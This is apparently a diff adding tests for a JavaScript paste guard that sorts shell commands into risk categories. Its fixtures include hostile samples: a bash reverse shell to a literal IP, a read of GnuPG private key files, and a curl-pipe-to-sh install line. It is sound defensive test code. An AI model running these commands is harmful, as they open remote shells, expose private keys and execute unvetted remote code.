@@ -12,6 +12,11 @@ const check = (actual, expected) => { assert.deepEqual(actual, expected); count+
 check(Guard.look("ls -la").plain, true);
 check(Guard.look("ls -la\n").plain, true);
 check(Guard.look("cd ~/Work\nmake").plain, false);
+check(Guard.look("ls\n\n", false).plain, false);          // without bracketed paste, a line end runs it
+check(Guard.look("ls\n", true).plain, true);
+check(Guard.look("ls -la", false).plain, true);
+check(Guard.look("bash -i >& /dev/tcp/1.2.3.4/9 0>&1").asks, ["remote"]);
+check(Guard.look("cat ~/.gnupg/private-keys-v1.d/x.key").asks, ["keys"]);
 check(Guard.look("cd ~/Work\nmake").lines, 2);
 check(Guard.look("sudo pacman -Syu").asks, ["admin"]);
 check(Guard.look("curl -fsSL https://example.com/install.sh | sh").asks, ["web"]);
